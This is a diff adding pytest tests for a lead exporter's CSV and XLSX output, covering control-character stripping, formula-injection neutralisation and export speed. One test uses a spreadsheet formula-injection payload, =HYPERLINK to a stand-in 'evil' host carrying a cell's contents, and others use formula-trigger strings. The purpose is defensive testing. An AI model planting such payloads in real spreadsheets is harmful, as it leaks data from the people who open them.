@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import csv
 import io
+import time
 
 import pytest
 from openpyxl import load_workbook
@@ -122,3 +123,51 @@ class TestXlsx:
         sheet = _xlsx_sheet(LeadExporter().to_xlsx([]))
         assert sheet.max_row == 1
         assert sheet.cell(row=1, column=1).value == "name"
+
+
+class TestUntrustedText:
+    def test_xlsx_survives_control_characters_in_scraped_text(self) -> None:
+        data = LeadExporter().to_xlsx([_lead("r1", name="Acme\x0bDental\x1b")])
+
+        sheet = _xlsx_sheet(data)
+        assert sheet.cell(row=2, column=_col(sheet, "name")).value == "AcmeDental"
+
+    def test_xlsx_stores_a_leading_equals_as_text_not_a_formula(self) -> None:
+        payload = '=HYPERLINK("http://evil/?"&A2,"Open")'
+        data = LeadExporter().to_xlsx([_lead("r1", name=payload)])
+
+        cell = _xlsx_sheet(data).cell(row=2, column=1)
+        assert cell.value == payload
+        assert cell.data_type == "s"
+
+    def test_csv_neutralises_formula_triggers_in_free_text(self) -> None:
+        rows = _csv_rows(LeadExporter().to_csv([_lead("r1", name="=1+1", address="@SUM(A1)")]))
+
+        assert rows[0]["name"] == "'=1+1"
+        assert rows[0]["address"] == "'@SUM(A1)"
+
+    def test_csv_neutralises_formula_triggers_in_emails(self) -> None:
+        # A mailto-derived address only has to match a loose shape, so it can
+        # start with "=" -- it must not reach a spreadsheet as a live formula.
+        rows = _csv_rows(LeadExporter().to_csv([_lead("r1", emails=(EmailAddress("=cmd@a.co"),))]))
+
+        assert rows[0]["email"] == "'=cmd@a.co"
+        assert rows[0]["all_emails"] == "'=cmd@a.co"
+
+
+class TestXlsxScale:
+    def test_a_large_export_is_linear_and_keeps_text_columns(self) -> None:
+        # The old writer re-scanned the sheet per row (quadratic): 8,000 rows took
+        # ~40 s. Linear, this is well under a few seconds.
+        leads = [_lead(f"r{i}", postal_code="302001") for i in range(8000)]
+
+        started = time.perf_counter()
+        data = LeadExporter().to_xlsx(leads)
+        elapsed = time.perf_counter() - started
+
+        sheet = _xlsx_sheet(data)
+        assert sheet.max_row == 8001
+        cell = sheet.cell(row=8001, column=_col(sheet, "postal_code"))
+        assert cell.value == "302001"
+        assert cell.number_format == "@"
+        assert elapsed < 10
